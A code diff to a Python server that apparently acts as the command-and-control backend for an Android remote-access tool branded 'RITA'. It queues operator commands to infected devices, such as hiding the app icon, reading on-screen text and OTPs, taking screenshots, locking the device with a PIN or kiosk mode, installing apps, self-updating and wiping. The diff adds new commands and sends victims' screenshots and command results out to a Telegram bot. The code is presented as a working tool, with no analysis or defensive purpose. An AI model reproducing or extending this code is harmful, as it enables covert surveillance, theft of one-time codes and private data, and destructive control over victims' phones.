@@ -5,9 +5,9 @@ Endpoints:
   GET  /health
   POST /api       -> device heartbeat + telemetry in, command queue out
   POST /api/upload-> screenshot / bulk payload
-  POST /queue     -> operator terminal pushes commands to a device
+  POST /queue     -> operator terminal pushes commands to a device (wakes queued work on next poll)
   GET  /events    -> telemetry stream (optional ?since=N)
-  GET  /uploads   -> uploaded frames (optional ?since=N)
+  GET  /uploads   -> uploaded frames (optional ?since=N); real screenshots are also pushed to Telegram
   GET  /devices   -> last known state per device_id
   GET  /screen    -> latest JPEG frame
   GET  /screen.json
@@ -49,12 +49,14 @@ TG_API = "https://api.telegram.org/bot"
 CMD_KEYS = {"kiosk_lock", "kiosk_release", "lock_screen", "set_pin", "clear_pin",
             "camera_off", "camera_on", "hide_icon", "show_icon", "policy_state",
             "home", "back", "recents", "notifications", "quick_settings",
-            "power_dialog", "launch_app", "kill_app", "list_apps", "app_info",
+            "power_dialog", "launch_app", "open_url", "kill_app", "list_apps", "app_info",
             "install_app", "uninstall_app", "tap", "swipe", "type_text",
-            "click_text", "screen_text", "otp", "screenshot", "wipe"}
+            "click_text", "screen_text", "otp", "screenshot", "self_update",
+            "reboot", "wipe"}
 NUMERIC_KEYS = {"x", "y", "x1", "y1", "x2", "y2", "duration"}
 
 LOCK = threading.Lock()
+LAST_PERSIST = 0.0
 COMMANDS = {}
 EVENTS = []
 UPLOADS = []
@@ -77,7 +79,10 @@ def load_state():
         COMMANDS = s.get("commands", {})
         EVENTS = s.get("events", [])[-500:]
         DEVICES = s.get("devices", {})
-        UPLOADS = s.get("uploads", [])[-30:]
+        UPLOADS = s.get("uploads", [])[-40:]
+        for item in UPLOADS:
+            if isinstance(item, dict):
+                item.pop("token", None)
         ONLINE_SENT = set(s.get("online_sent", []))
         log("state_loaded events=%d devices=%d" % (len(EVENTS), len(DEVICES)))
     except Exception as e:
@@ -85,6 +90,7 @@ def load_state():
 
 
 def save_state():
+    global LAST_PERSIST
     try:
         tmp = STATE_FILE + ".tmp"
         with open(tmp, "w", encoding="utf-8") as f:
@@ -92,10 +98,11 @@ def save_state():
                 "commands": COMMANDS,
                 "events": EVENTS[-500:],
                 "devices": DEVICES,
-                "uploads": UPLOADS[-30:],
+                "uploads": UPLOADS[-40:],
                 "online_sent": sorted(ONLINE_SENT),
             }, f, separators=(",", ":"), ensure_ascii=False)
         os.replace(tmp, STATE_FILE)
+        LAST_PERSIST = time.time()
     except Exception as e:
         log("state_save_failed: %s" % e)
 
@@ -208,8 +215,16 @@ def forward_telegram_event(item):
         tg_send(text)
     elif item.get("id"):
         # command result returned by the device
-        compact = {k: v for k, v in item.items() if k in ("id", "event", "cmd", "ok", "status", "result", "error", "data")}
-        tg_send("RITA · RESULT " + json.dumps(compact, ensure_ascii=False)[:1200])
+        keep = ("id", "event", "cmd", "ok", "status", "queued", "queued_upload", "released",
+                "lock_task", "kiosk", "kiosk_requested", "tier", "device_owner", "device_admin",
+                "accessibility", "notifications", "sms", "projection", "code", "width", "height",
+                "bytes", "error", "result", "data", "was_locked")
+        compact = {k: v for k, v in item.items() if k in keep}
+        if isinstance(item.get("text"), str):
+            compact["text"] = item["text"][:1500]
+        if isinstance(item.get("packages"), list):
+            compact["packages_count"] = len(item["packages"])
+        tg_send("RITA · RESULT " + json.dumps(compact, ensure_ascii=False)[:3000])
 
 
 def tg_inline():
@@ -217,15 +232,21 @@ def tg_inline():
             "/status · /devices · /events [N]\n"
             "/use <did> · /queue <cmd> [k=v ...]\n"
             "/photo · /id · /help\n"
-            "أوامر مباشرة: kiosk_lock · otp · screen_text · screenshot")
+            "أوامر مباشرة: kiosk_lock · kiosk_release · screenshot · screen_text · otp\n"
+            "tap x=.. y=.. · swipe x1=.. y1=.. x2=.. y2=.. · type_text text=.. · click_text labels=A|B\n"
+            "launch_app package=.. · kill_app package=.. · list_apps · app_info package=..\n"
+            "install_app url=.. · uninstall_app package=.. · self_update · reboot · wipe")
 
 
 def parse_kv(tokens):
+    """Parses k=v pairs; tokens without '=' continue the previous value (supports spaces in text)."""
     args = {}
-    for t in tokens:
-        if "=" not in t:
-            continue
-        k, v = t.split("=", 1)
+    cur_key = None
+    cur_val = []
+
+    def store(k, v):
+        if k is None:
+            return
         if k in NUMERIC_KEYS:
             try:
                 v = float(v) if "." in v else int(v)
@@ -234,6 +255,17 @@ def parse_kv(tokens):
         elif v.lower() in ("true", "false"):
             v = v.lower() == "true"
         args[k] = v
+
+    for t in tokens:
+        if "=" in t:
+            if cur_key is not None:
+                store(cur_key, " ".join(cur_val))
+            cur_key, first = t.split("=", 1)
+            cur_val = [first]
+        elif cur_key is not None:
+            cur_val.append(t)
+    if cur_key is not None:
+        store(cur_key, " ".join(cur_val))
     return args
 
 
@@ -512,6 +544,7 @@ class Handler(BaseHTTPRequestHandler):
 
         did = body.get("device_id", "unknown")
         notify = []
+        upload_photo = None
         with LOCK:
             if u.path == "/queue":
                 cmds = body.get("commands", [])
@@ -524,14 +557,19 @@ class Handler(BaseHTTPRequestHandler):
                 return
 
             if u.path == "/api/upload":
-                UPLOADS.append(body)
-                UPLOADS[:] = UPLOADS[-30:]
+                entry = dict(body) if isinstance(body, dict) else {"value": body}
+                entry.pop("token", None)  # never persist the shared secret inside upload records
+                UPLOADS.append(entry)
+                UPLOADS[:] = UPLOADS[-40:]
                 save_state()
                 self.send_json(200, {"stored": True, "index": len(UPLOADS)})
-                return
-
-            if u.path == "/api":
+                frame = entry.get("frame")
+                if entry.get("kind") == "screenshot" and entry.get("device_id") and isinstance(frame, dict) and frame.get("data"):
+                    upload_photo = (frame, str(entry.get("device_id")))
+            elif u.path == "/api":
                 evs = body.get("events", [])
+                if not isinstance(evs, list):
+                    evs = []
                 EVENTS.extend(evs)
                 EVENTS[:] = EVENTS[-500:]
                 if body.get("state"):
@@ -545,17 +583,30 @@ class Handler(BaseHTTPRequestHandler):
                 notify.extend(("event", None, e) for e in evs)
                 queue = COMMANDS.get(did, [])
                 COMMANDS[did] = []
-                save_state()
+                # Persist every queue/event change; idle heartbeats only refresh the device row every 5s.
+                if evs or queue or (time.time() - LAST_PERSIST) >= 5.0:
+                    save_state()
                 self.send_json(200, {"commands": queue})
+            else:
+                self.send_json(404, {})
+                return
 
+        if upload_photo:
+            frame, did_up = upload_photo
+            try:
+                raw = base64.b64decode(frame["data"])
+                caption = "RHM RITA · SCREENSHOT\n%sx%s · %.1f KB · %s" % (
+                    frame.get("width", "?"), frame.get("height", "?"), len(raw) / 1024.0, did_up[:16])
+                if tg_send_photo(raw, caption):
+                    log("telegram_screenshot_sent %d bytes" % len(raw))
+            except Exception as e:
+                log("screenshot_forward_failed: %s" % e)
         for kind, key, payload in notify:
             if kind == "online":
                 notify_online(key, payload)
             else:
                 forward_telegram_event(payload)
         return
-
-        self.send_json(404, {})
 
 
 def main():
